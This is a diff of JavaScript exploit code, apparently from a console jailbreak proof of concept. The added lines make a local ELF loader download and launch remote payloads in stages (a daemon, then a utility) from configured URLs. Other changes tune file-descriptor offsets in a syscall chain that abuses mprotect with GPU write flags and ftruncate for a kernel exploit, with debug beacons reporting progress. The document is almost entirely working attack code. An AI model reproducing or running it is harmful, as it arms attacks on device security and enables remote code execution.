@@ -128,13 +128,64 @@ function p756Sync(tag, data) { try { send_beacon_sync(tag, data); } catch (e) {}
 let p756HenAutoloadStarted = false;
 function p756HenAutoload() {
   const url = globalThis.HEN_AUTOLOAD_URL;
+  const utilUrl = globalThis.HEN_UTIL_URL || '';
   if (!url || p756HenAutoloadStarted) return;
   p756HenAutoloadStarted = true;
-  const target = 'http://127.0.0.1:9021/?uri=' + encodeURIComponent(url) + '&t=' + Date.now();
-  let tries = 0;
+  const base = 'http://127.0.0.1:9021/?uri=';
   function report(data) {
     try { if (typeof send_beacon_sync === 'function') send_beacon_sync('HEN_PULL', data); } catch (e) {}
   }
+  if (utilUrl) {
+    let tries = 0, daemonReady = false, utilStarted = false;
+    function startUtil(reason) {
+      if (utilStarted) return;
+      utilStarted = true;
+      try {
+        const x2 = new XMLHttpRequest();
+        x2.open('GET', base + encodeURIComponent(utilUrl) + '&t=' + Date.now(), true);
+        x2.timeout = 0;
+        x2.onload = function () { report('stage=util|status=' + x2.status + '|len=' + String(x2.responseText || '').length); };
+        x2.onerror = function () { report('stage=util|status=error'); };
+        x2.send();
+      } catch (e) { report('stage=util|status=exception'); }
+    }
+    function startDaemon() {
+      tries++;
+      try {
+        const x1 = new XMLHttpRequest();
+        x1.open('GET', base + encodeURIComponent(url) + '&t=' + Date.now(), true);
+        x1.timeout = 0;
+        x1.onprogress = function () {
+          const t = String(x1.responseText || '');
+          if (!daemonReady && (t.indexOf('control_tcp') >= 0 || t.indexOf('private elfldr ready') >= 0)) {
+            daemonReady = true;
+            setTimeout(function () { startUtil('daemon-ready'); }, 2500);
+          }
+        };
+        x1.onload = function () {
+          const t = String(x1.responseText || '');
+          if (!daemonReady && (t.indexOf('control_tcp') >= 0 || t.indexOf('private elfldr ready') >= 0)) {
+            daemonReady = true;
+            setTimeout(function () { startUtil('daemon-load'); }, 1500);
+          }
+          report('stage=daemon|status=' + x1.status + '|len=' + t.length);
+        };
+        x1.onerror = function () {
+          if (tries < 3) setTimeout(startDaemon, 1500);
+          else report('tries=' + tries + '|status=error|stage=daemon');
+        };
+        x1.send();
+        setTimeout(function () { if (!utilStarted) startUtil('timer'); }, 4500);
+      } catch (e) {
+        if (tries < 3) setTimeout(startDaemon, 1500);
+        else report('tries=' + tries + '|status=exception|stage=daemon');
+      }
+    }
+    setTimeout(startDaemon, 1200);
+    return;
+  }
+  const target = 'http://127.0.0.1:9021/?uri=' + encodeURIComponent(url) + '&t=' + Date.now();
+  let tries = 0;
   function attempt() {
     tries++;
     let settled = false;
@@ -724,14 +775,15 @@ function poc_run() {
   if (R === 9) {
     if (q.stop) return [p756E()];
     const calls = [];
-    calls.push({ raw: p756DupRaw(t, q.zeroFd, 82), tag: 'd9a' });
+    const fdShift = Math.max(0, Math.min(60, ((q.preEndFd > 0 ? q.preEndFd : 4013) - 4013)));
+    calls.push({ raw: p756DupRaw(t, q.zeroFd, 82 - fdShift), tag: 'd9a' });
     calls.push(p756S(74, [P756_P, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R], 'mprotectCOW'));
     calls.push(p756S(74, [P756_P, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R | P756_PROT_GPU_W], 'mprotectGPUW'));
     calls.push(p756S(480, [q.shmFd, 0], 'trunc0'));
     calls.push(p756S(74, [P756_P2, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R], 'mprotectCOW2'));
     calls.push(p756S(74, [P756_P2, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R | P756_PROT_GPU_W], 'mprotectGPUW2'));
     calls.push(p756S(480, [q.shm2Fd, 0], 'trunc2'));
-    calls.push({ raw: p756DupRaw(t, q.zeroFd, 598), tag: 'd9b' });
+    calls.push({ raw: p756DupRaw(t, q.zeroFd, 598 + fdShift), tag: 'd9b' });
     calls.push(p756E());
     q.ridx = {}; calls.forEach((c, i) => { if (c.tag) q.ridx[c.tag] = i + 1; });
     return calls;
@@ -747,8 +799,9 @@ function poc_run() {
   if (R === 15) {
     if (q.stop) return [p756E()];
     const calls = [];
-    calls.push({ raw: p756DupRaw(t, q.zeroFd, 98), tag: 'd15a' });
-    calls.push({ raw: p756DupRaw(t, q.zeroFd, 41), tag: 'd15b' });
+    const fdShift15 = Math.max(0, Math.min(60, ((q.preEndFd > 0 ? q.preEndFd : 4013) - 4013)));
+    calls.push({ raw: p756DupRaw(t, q.zeroFd, 98 - fdShift15), tag: 'd15a' });
+    calls.push({ raw: p756DupRaw(t, q.zeroFd, 41 + fdShift15), tag: 'd15b' });
     calls.push(p756S(41, [q.zeroFd], 'dupEnd'));
     calls.push(p756S(4, [q.sv0, q.pm4, P756_PAGES * 0x1c], 'writeCmdR3'));
     calls.push(p756S(3, [q.sv1, P756_CMD, P756_PAGES * 0x1c], 'readCmdR3'));
@@ -1299,7 +1352,8 @@ function poc_done() {
     const pdc = rv('mprotectCOW'), pdg = rv('mprotectGPUW'), tr0 = rv('trunc0');
     const pdc2 = rv('mprotectCOW2'), pdg2 = rv('mprotectGPUW2'), tr2b = rv('trunc2');
     const err = p756ReadErrno(v, q);
-    p756Sync('P756D2', `mpc=${pdc}|mpg=${pdg}|tr0=${tr0}|mpc2=${pdc2}|mpg2=${pdg2}|tr2=${tr2b}|err=${err}`);
+    const fdShiftDbg = Math.max(0, Math.min(60, ((q.preEndFd > 0 ? q.preEndFd : 4013) - 4013)));
+    p756Sync('P756D2', `mpc=${pdc}|mpg=${pdg}|tr0=${tr0}|mpc2=${pdc2}|mpg2=${pdg2}|tr2=${tr2b}|preEndFd=${q.preEndFd}|fdShift=${fdShiftDbg}|d9a=${82 - fdShiftDbg}|d9b=${598 + fdShiftDbg}|err=${err}`);
     return false;
   }
   if (R >= 10 && R <= 14) return false;
